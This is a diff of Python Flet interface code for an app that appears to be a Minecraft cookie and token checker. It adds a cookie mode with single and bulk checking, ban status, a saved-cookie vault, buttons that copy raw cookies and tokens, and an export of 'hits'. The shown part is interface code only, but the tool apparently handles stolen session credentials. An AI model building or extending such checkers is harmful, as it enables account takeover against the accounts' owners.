+                cards_col.append(
+                    glass_card(
+                        ft.Column(
+                            [
+                                ft.Row(
+                                    [
+                                        ft.Image(src=f"https://mc-heads.net/avatar/{raw_uid}/64", width=40, height=40, border_radius=10) if raw_uid else ft.Icon(ICONS.PERSON, size=36, color=th["accent"]),
+                                        ft.Column(
+                                            [
+                                                ft.Text(uname, size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
+                                                ft.Text(f"{em} • {own}", size=10, color=th["text_muted"]),
+                                                ft.Text(f"Capes: {len(capes)} • Donut: {money}", size=11, color=th["text_secondary"]),
+                                            ],
+                                            spacing=1,
+                                            expand=True,
+                                        ),
+                                        badge_pill(item.get("hypixel_tag", "IDLE"), item.get("hypixel_tag", "IDLE")),
+                                    ],
+                                    spacing=10,
+                                ),
+                                ft.Row(
+                                    [
+                                        ft.ElevatedButton("Load", icon=ICONS.LOGIN, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_mk_load(item)),
+                                        ft.IconButton(icon=ICONS.COPY, icon_color="#10B981", tooltip="Copy MC Token", on_click=lambda _, t=item.get("token", ""): copy_text(t, "MC Token", sensitive=True)),
+                                        ft.IconButton(icon=ICONS.KEY, icon_color=th["accent"], tooltip="Copy Raw Cookie", on_click=lambda _, c=item.get("raw_cookie", ""): copy_text(c, "Raw Cookie", sensitive=True)),
+                                        ft.IconButton(icon=ICONS.DELETE_OUTLINE, icon_color="#EF4444", tooltip="Delete", on_click=_mk_del(real_idx, uname)),
+                                    ],
+                                    spacing=4,
+                                ),
+                            ],
+                            spacing=8,
+                        ),
+                        padding=14,
+                    )
+                )
+
+        return ft.Column(
+            [
+                ft.Row(
+                    [
+                        section_label(f"SAVED COOKIES ({len(filtered)}/{len(saved_cookies)})"),
+                        ft.Row(
+                            [
+                                ft.IconButton(
+                                    icon=ICONS.DOWNLOAD,
+                                    icon_color="#10B981",
+                                    icon_size=20,
+                                    tooltip="Export Filtered MC Tokens (1/line)",
+                                    on_click=lambda _: trigger_text_export(
+                                        build_clean_vault_tokens_export([it for _, it in filtered]),
+                                        f"{len(filtered)} cookie MC tokens (1/line)",
+                                        f"cookie_vault_{cat.lower()}_hits.txt",
+                                        copy_to_clip=True,
+                                    ),
+                                ),
+                                ft.IconButton(
+                                    icon=ICONS.REFRESH,
+                                    icon_color=th["accent"],
+                                    icon_size=20,
+                                    tooltip="Refresh Cookie Vault",
+                                    on_click=lambda _: (load_encrypted_data(), render_active_screen(), toast("Cookie vault refreshed!")),
+                                ),
+                            ],
+                            spacing=0,
+                        ),
+                    ],
+                    alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                ),
+                glass_card(ft.Row([seg_btn("All", "ALL"), seg_btn("Banned", "BANNED"), seg_btn("Unbanned", "UNBANNED")], spacing=4), padding=6, radius=16),
+                glass_input(
+                    "Search Saved Cookies",
+                    value=cookie_vault_state["query"],
+                    hint="Filter by username, email, or UUID...",
+                    prefix_icon=ICONS.SEARCH,
+                    on_change=lambda e: (cookie_vault_state.__setitem__("query", e.control.value or ""), render_active_screen()),
+                ),
+                *cards_col,
+            ],
+            spacing=12,
+            scroll=ft.ScrollMode.AUTO,
+        )
+
     def build_info_screen():
         th = T()
 
@@ -3796,9 +5520,43 @@ def main(page: ft.Page):
     top_bar_container = ft.Container()
     bg_shell = ft.Container(expand=True, animate=ft.Animation(300, "easeOut"))
 
+    def _build_nav_destinations():
+        if app_mode["mode"] == "cookie":
+            return [
+                ft.NavigationBarDestination(icon=ICONS.KEY, selected_icon=ICONS.KEY, label="Cookie"),
+                ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Bulk"),
+                ft.NavigationBarDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Bans"),
+                ft.NavigationBarDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved"),
+                ft.NavigationBarDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
+            ]
+        return [
+            ft.NavigationBarDestination(icon=ICONS.PERSON_OUTLINE, selected_icon=ICONS.PERSON, label="Single"),
+            ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Multi"),
+            ft.NavigationBarDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Bans"),
+            ft.NavigationBarDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved"),
+            ft.NavigationBarDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
+        ]
+
+    def switch_app_mode(target_mode):
+        if target_mode not in ("token", "cookie"):
+            return
+        app_mode["mode"] = target_mode
+        nav_state["index"] = 0
+        nav_bar.destinations = _build_nav_destinations()
+        nav_bar.selected_index = 0
+        page.drawer = build_drawer()
+        render_shell_header()
+        render_active_screen()
+        toast(
+            "Switched to MC Cookie Checker Menu!" if target_mode == "cookie" else "Switched to MC Token Checker Menu!",
+            "#0D9488" if target_mode == "cookie" else "#4F46E5",
+        )
+
     def render_shell_header():
         th = T()
-        logged = bool(session["token"] and session["name"])
+        is_cookie = app_mode["mode"] == "cookie"
+        active_name = cookie_session["name"] if is_cookie else session["name"]
+        logged = bool((cookie_session["token"] and cookie_session["name"]) if is_cookie else (session["token"] and session["name"]))
         pill_bg, pill_fg, _ = tag_colors("UNBANNED" if logged else "IDLE")
         top_bar_container.bgcolor = th["glass_bg"]
         top_bar_container.border = ft.border.only(bottom=ft.BorderSide(1, th["glass_border"]))
@@ -3810,8 +5568,18 @@ def main(page: ft.Page):
                         ft.IconButton(icon=ICONS.MENU, icon_color=th["text_primary"], on_click=lambda _: open_drawer()),
                         ft.Column(
                             [
-                                ft.Text(APP_TITLE, size=16, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                ft.Text(APP_SUBTITLE.upper(), size=10, weight=ft.FontWeight.BOLD, color=th["accent"]),
+                                ft.Text(
+                                    "Grim Cookie Checker" if is_cookie else APP_TITLE,
+                                    size=16,
+                                    weight=ft.FontWeight.BOLD,
+                                    color=th["text_primary"],
+                                ),
+                                ft.Text(
+                                    "COOKIE MODE • v7.4" if is_cookie else APP_SUBTITLE.upper(),
+                                    size=10,
+                                    weight=ft.FontWeight.BOLD,
+                                    color="#14B8A6" if is_cookie else th["accent"],
+                                ),
                             ],
                             spacing=0,
                         ),
@@ -3824,7 +5592,7 @@ def main(page: ft.Page):
                             bgcolor=pill_bg,
                             padding=ft.padding.symmetric(horizontal=10, vertical=5),
                             border_radius=999,
-                            content=ft.Text(session["name"] or "Guest", size=11, weight=ft.FontWeight.BOLD, color=pill_fg),
+                            content=ft.Text(active_name or ("Cookie" if is_cookie else "Guest"), size=11, weight=ft.FontWeight.BOLD, color=pill_fg),
                         ),
                         ft.IconButton(
                             icon=ICONS.INFO_OUTLINE,
@@ -3841,14 +5609,24 @@ def main(page: ft.Page):
 
     def render_active_screen():
         idx = nav_state["index"]
-        builders = [
-            build_single_screen,
-            build_multi_screen,
-            build_ban_screen,
-            build_saved_screen,
-            build_settings_screen,
-            build_info_screen,
-        ]
+        if app_mode["mode"] == "cookie":
+            builders = [
+                build_cookie_single_screen,
+                build_cookie_bulk_screen,
+                build_ban_screen,
+                build_cookie_saved_screen,
+                build_settings_screen,
+                build_info_screen,
+            ]
+        else:
+            builders = [
+                build_single_screen,
+                build_multi_screen,
+                build_ban_screen,
+                build_saved_screen,
+                build_settings_screen,
+                build_info_screen,
+            ]
         content_switcher.content = builders[idx]()
         try:
             page.update()
@@ -3869,13 +5647,49 @@ def main(page: ft.Page):
     def on_drawer_change(e):
         idx = e.control.selected_index
         page.drawer.open = False
-        if idx == 6:
+        if idx == 0:
+            next_mode = "token" if app_mode["mode"] == "cookie" else "cookie"
+            switch_app_mode(next_mode)
+            return
+        if idx == 7:
             clear_active_session()
             return
-        switch_tab(idx)
+        switch_tab(idx - 1)
 
     def build_drawer():
         th = T()
+        is_cookie = app_mode["mode"] == "cookie"
+        swap_icon = getattr(ICONS, "SWAP_HORIZ", ICONS.REFRESH)
+        if is_cookie:
+            return ft.NavigationDrawer(
+                bgcolor=th["page_bg"],
+                on_change=on_drawer_change,
+                controls=[
+                    ft.Container(
+                        padding=18,
+                        margin=ft.margin.only(left=12, right=12, top=28, bottom=12),
+                        border_radius=18,
+                        gradient=ft.LinearGradient(colors=["#0F766E", "#0284C7", "#4F46E5"]),
+                        content=ft.Column(
+                            [
+                                ft.Text("Grim Cookie Checker", size=18, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
+                                ft.Text(f"MC Cookie Mode • v{APP_VERSION} • by {OWNER_NAME}", size=11, color="#CCFBF1"),
+                            ],
+                            spacing=2,
+                        ),
+                    ),
+                    ft.NavigationDrawerDestination(icon=swap_icon, selected_icon=swap_icon, label="Switch to Token Checker"),
+                    ft.Divider(thickness=1, color=th["divider"]),
+                    ft.NavigationDrawerDestination(icon=ICONS.KEY, selected_icon=ICONS.KEY, label="Single Cookie Check"),
+                    ft.NavigationDrawerDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Bulk Cookie Check"),
+                    ft.NavigationDrawerDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Cookie Ban Check"),
+                    ft.NavigationDrawerDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved Cookies"),
+                    ft.NavigationDrawerDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
+                    ft.NavigationDrawerDestination(icon=ICONS.INFO_OUTLINE, selected_icon=ICONS.INFO, label="Info & What's New"),
+                    ft.Divider(thickness=1, color=th["divider"]),
+                    ft.NavigationDrawerDestination(icon=ICONS.LOGOUT, label="Clear Active Session"),
+                ],
+            )
         return ft.NavigationDrawer(
             bgcolor=th["page_bg"],
             on_change=on_drawer_change,
@@ -3888,11 +5702,13 @@ def main(page: ft.Page):
                     content=ft.Column(
                         [
                             ft.Text(APP_TITLE, size=18, weight=ft.FontWeight.BOLD, color="#FFFFFF"),
-                            ft.Text(f"v{APP_VERSION} • by {OWNER_NAME}", size=11, color="#E0E7FF"),
+                            ft.Text(f"MC Token Mode • v{APP_VERSION} • by {OWNER_NAME}", size=11, color="#E0E7FF"),
                         ],
                         spacing=2,
                     ),
                 ),
+                ft.NavigationDrawerDestination(icon=swap_icon, selected_icon=swap_icon, label="Switch to Cookie Checker"),
+                ft.Divider(thickness=1, color=th["divider"]),
                 ft.NavigationDrawerDestination(icon=ICONS.PERSON_OUTLINE, selected_icon=ICONS.PERSON, label="Single Token Check"),
                 ft.NavigationDrawerDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Multi Token Check"),
                 ft.NavigationDrawerDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Ban Check"),
@@ -3907,13 +5723,7 @@ def main(page: ft.Page):
     nav_bar = ft.NavigationBar(
         selected_index=0,
         on_change=lambda e: switch_tab(e.control.selected_index),
-        destinations=[
-            ft.NavigationBarDestination(icon=ICONS.PERSON_OUTLINE, selected_icon=ICONS.PERSON, label="Single"),
-            ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Multi"),
-            ft.NavigationBarDestination(icon=ICONS.SHIELD_OUTLINED, selected_icon=ICONS.SHIELD, label="Bans"),
-            ft.NavigationBarDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved"),
-            ft.NavigationBarDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
-        ],
+        destinations=_build_nav_destinations(),
     )
 
     main_layout = ft.SafeArea(
